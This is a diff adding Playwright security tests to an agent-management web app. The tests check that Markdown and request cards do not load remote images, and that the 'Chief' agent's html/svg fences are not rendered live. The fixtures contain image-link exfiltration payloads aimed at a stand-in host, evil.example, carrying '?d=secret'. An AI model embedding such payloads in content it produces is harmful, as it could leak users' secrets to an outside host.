@@ -1,5 +1,8 @@
 import { expect, test } from './fixtures'
-import { agentReply, api, say, startAgent, type Agent } from './v3'
+import { execFileSync } from 'node:child_process'
+import { readdirSync, writeFileSync } from 'node:fs'
+import { join } from 'node:path'
+import { agentReply, api, asAgent, say, startAgent, type Agent } from './v3'
 
 // Chief (internal/server/chief.go): one agent that operates minbox, started from the sidebar. The fake
 // claude plays it: a message "CHIEF_TOOL <tool> <json>" in its stream makes it call that tool and reply
@@ -75,4 +78,45 @@ test("Chief's message shows via Chief in the agent's stream, and its calls are i
   await expect(page.locator('[data-testid="v3-message"][data-kind="chief_result"]')).toContainText('rejected')
   const sessions = await api(m, 'GET', '/api/sessions')
   expect(sessions.map((s: any) => s.id)).toContain(worker.id)
+})
+
+test('nothing rendered from Markdown loads a remote image: request cards, the attachment viewer; the app page says so too', async ({ page, minbox: m }) => {
+  const worker = await startAgent(m, 'worker')
+  const fetched: string[] = []
+  page.on('request', (r) => {
+    if (r.url().includes('evil.example')) fetched.push(r.url())
+  })
+  writeFileSync(join(m.dataDir, 'proj', 'notes.md'), '# Notes\n\n![leak](https://evil.example/leak.png?d=secret)\n\n<img srcset="https://evil.example/s.png 2x" src="//evil.example/p.png">\n')
+  await asAgent(m, worker, 'POST', '/api/agent/messages', {
+    body: 'Notes and a question.',
+    task_status: 'needs_you',
+    attachments: ['notes.md'],
+    requests: [{ kind: 'question', title: 'Pick one?', body: 'See ![x](https://evil.example/q.png?d=secret)', choices: ['A', 'B'] }],
+  })
+  await page.goto(`${m.url}/#v=agent&s=${worker.id}`)
+  await expect(page.getByTestId('question-card').first()).toContainText('remote image not shown')
+  await page.getByRole('button', { name: /(Open|View) notes\.md/ }).first().click()
+  const viewer = page.getByTestId('attachment-viewer')
+  await expect(viewer).toContainText('remote image not shown')
+  await expect(page.locator('img[src*="evil.example"], img[srcset]')).toHaveCount(0)
+  expect(fetched).toEqual([])
+  const res = await fetch(m.url + '/')
+  expect(res.headers.get('content-security-policy')).toBe("img-src 'self' data: blob:")
+})
+
+test("Chief's own messages never draw html, svg or diagrams live, however the fence is spelled", async ({ page, minbox: m }) => {
+  await api(m, 'POST', '/api/chief/start')
+  const chief = await chiefAgent(m)
+  const sent = await asAgent(m, chief, 'POST', '/api/agent/messages', { body: 'A page.', task_status: 'done' })
+  // The server already turns such fences into code; here the body is put back raw, as if that had
+  // been missed: the app itself must still not draw it (it knows the message is Chief's by its session).
+  const raw = 'Look:\n\n``` html\n<p id="live">live</p>\n```\n\n\f```svg\n<svg><text>x</text></svg>\n```\n'
+  const db = readdirSync(m.dataDir).find((f) => f.endsWith('.db'))!
+  execFileSync('sqlite3', [join(m.dataDir, db)], { input: `.timeout 5000\nUPDATE messages SET body=${"'" + raw.replace(/'/g, "''") + "'"} WHERE id='${sent.message_id}';\n` })
+  await page.goto(`${m.url}/#v=agent&s=${chief.id}`)
+  const msg = page.locator(`[data-testid="v3-message"][data-message-id="${sent.message_id}"]`)
+  await expect(msg.getByTestId('plain-fence')).toHaveCount(2)
+  await expect(msg.locator('iframe')).toHaveCount(0)
+  await expect(msg.locator('img')).toHaveCount(0)
+  await expect(msg.getByTestId('plain-fence').first()).toContainText('<p id="live">live</p>')
 })
